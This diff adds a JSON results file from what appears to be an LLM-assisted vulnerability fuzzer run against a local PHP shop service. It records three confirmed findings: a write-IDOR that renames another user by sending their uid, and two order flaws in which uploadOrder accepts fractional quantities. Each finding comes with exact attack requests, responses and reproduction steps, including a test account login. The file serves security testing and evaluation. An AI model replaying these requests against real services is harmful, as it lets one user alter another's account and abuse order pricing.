@@ -1,0 +1,477 @@
+{
+  "target": "Shuyun123-AppShopService",
+  "llm_enabled": true,
+  "per_class": {
+    "logic_param": {
+      "tp": 2,
+      "fp": 0,
+      "fn": 0
+    },
+    "write_idor": {
+      "tp": 1,
+      "fp": 0,
+      "fn": 0
+    }
+  },
+  "confirmed_findings": [
+    {
+      "hypothesis_id": "write-idor-1",
+      "vuln_class": "write_idor",
+      "status": "confirmed",
+      "evidence": {
+        "owner_baseline": {
+          "status": 200,
+          "size": 75,
+          "body": {
+            "uid": "39",
+            "iconImg": null,
+            "signName": null,
+            "userName": "fz-victim-idorfuzz"
+          }
+        },
+        "attacker_write_request": {
+          "method": "POST",
+          "url": "http://localhost:9088/index.php/Home/Index/updateUserSettingName",
+          "identity": "attacker",
+          "body": {
+            "uid": "39",
+            "type": 1,
+            "value": "fz-victim-idorfuzz-b"
+          }
+        },
+        "attacker_write_response": {
+          "status": 200,
+          "size": 4,
+          "body": "0200"
+        },
+        "owner_readback_response": {
+          "status": 200,
+          "size": 77,
+          "body": {
+            "uid": "39",
+            "iconImg": null,
+            "signName": null,
+            "userName": "fz-victim-idorfuzz-b"
+          }
+        }
+      },
+      "repro_steps": [
+        "As victim: GET /index.php/Home/Index/login?phone=13800000002&password=Passw0rd123 -> 'userName' = 'fz-victim-idorfuzz'",
+        "As attacker: POST /index.php/Home/Index/updateUserSettingName with body['uid']='39' (not the attacker's own id) and 'value'='fz-victim-idorfuzz-b'",
+        "As victim: GET /index.php/Home/Index/login?phone=13800000002&password=Passw0rd123 -> 'userName' = 'fz-victim-idorfuzz-b' = write-IDOR (attacker modified another user's object via a request body field)"
+      ],
+      "oracle": "write_idor",
+      "detail": "attacker (attacker) changed victim's 'userName' 'fz-victim-idorfuzz' -> 'fz-victim-idorfuzz-b' (sent 'fz-victim-idorfuzz-b', set) at /index.php/Home/Index/updateUserSettingName via body field 'uid'='39'",
+      "locus": {
+        "endpoint": "POST /index.php/Home/Index/updateUserSettingName",
+        "param": "value",
+        "value": "fz-victim-idorfuzz-b"
+      }
+    },
+    {
+      "hypothesis_id": "logic-3",
+      "vuln_class": "logic_param",
+      "status": "confirmed",
+      "evidence": {
+        "mutating_request": {
+          "method": "POST",
+          "url": "http://localhost:9088/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 0.01
+          }
+        },
+        "mutating_response": {
+          "status": 200,
+          "size": 4,
+          "body": "0200"
+        },
+        "final_response": {
+          "status": 200,
+          "size": 2731,
+          "body": [
+            {
+              "bid": "167",
+              "price": "3999.00",
+              "sum": "1",
+              "total": "1999.50",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "168",
+              "price": "3999.00",
+              "sum": "2",
+              "total": "7998.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "170",
+              "price": "3999.00",
+              "sum": "1000000",
+              "total": "1000000000.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "171",
+              "price": "3999.00",
+              "sum": "0",
+              "total": "39.99",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "172",
+              "price": "3999.00",
+              "sum": "0",
+              "total": "0.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "173",
+              "price": "3999.00",
+              "sum": "1000000",
+              "total": "1000000000.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "174",
+              "price": "3999.00",
+              "sum": "0",
+              "total": "39.99",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "175",
+              "price": "3999.00",
+              "sum": "1000000000",
+              "total": "1000000000.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "176",
+              "price": "3999.00",
+              "sum": "0",
+              "total": "39.99",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            }
+          ]
+        }
+      },
+      "repro_steps": [
+        "POST /index.php/Home/Index/uploadOrder",
+        "GET /index.php/Home/Index/getAllOrderData?uid=38"
+      ],
+      "oracle": "invariant",
+      "detail": "invariant 'sum >= 1' broken: server accepted sum=0.01 and completed the flow",
+      "locus": {
+        "endpoint": "POST http://localhost:9088/index.php/Home/Index/uploadOrder",
+        "param": "sum",
+        "value": 0.01
+      }
+    },
+    {
+      "hypothesis_id": "logic-5",
+      "vuln_class": "logic_param",
+      "status": "confirmed",
+      "evidence": {
+        "mutating_request": {
+          "method": "POST",
+          "url": "http://localhost:9088/index.php/Home/Index/uploadOrder",
+          "identity": "attacker",
+          "body": {
+            "pid": 6,
+            "uid": 38,
+            "sum": 1e-08
+          }
+        },
+        "mutating_response": {
+          "status": 200,
+          "size": 4,
+          "body": "0200"
+        },
+        "final_response": {
+          "status": 200,
+          "size": 3028,
+          "body": [
+            {
+              "bid": "167",
+              "price": "3999.00",
+              "sum": "1",
+              "total": "1999.50",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "168",
+              "price": "3999.00",
+              "sum": "2",
+              "total": "7998.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "170",
+              "price": "3999.00",
+              "sum": "1000000",
+              "total": "1000000000.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "171",
+              "price": "3999.00",
+              "sum": "0",
+              "total": "39.99",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "172",
+              "price": "3999.00",
+              "sum": "0",
+              "total": "0.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "173",
+              "price": "3999.00",
+              "sum": "1000000",
+              "total": "1000000000.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "174",
+              "price": "3999.00",
+              "sum": "0",
+              "total": "39.99",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "175",
+              "price": "3999.00",
+              "sum": "1000000000",
+              "total": "1000000000.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "176",
+              "price": "3999.00",
+              "sum": "0",
+              "total": "39.99",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            },
+            {
+              "bid": "177",
+              "price": "3999.00",
+              "sum": "0",
+              "total": "0.00",
+              "isPay": "0",
+              "isDeliver": "0",
+              "isComment": "0",
+              "type": "0",
+              "carrieroperator": "0",
+              "color": "0",
+              "storage": "0",
+              "productName": "iPhone 6s",
+              "uid": "38",
+              "pid": "6",
+              "img": "http://www.anumbrella.net/App/AppShopService/Uploads/img/5751585bb372f.jpg"
+            }
+          ]
+        }
+      },
+      "repro_steps": [
+        "POST /index.php/Home/Index/uploadOrder",
+        "GET /index.php/Home/Index/getAllOrderData?uid=38"
+      ],
+      "oracle": "invariant",
+      "detail": "invariant 'sum >= 1' broken: server accepted sum=1e-08 and completed the flow",
+      "locus": {
+        "endpoint": "POST http://localhost:9088/index.php/Home/Index/uploadOrder",
+        "param": "sum",
+        "value": 1e-08
+      }
+    }
+  ],
+  "seed": 1337,
+  "run_id": "20261202-233135",
+  "scored": false,
+  "extra": {}
+}
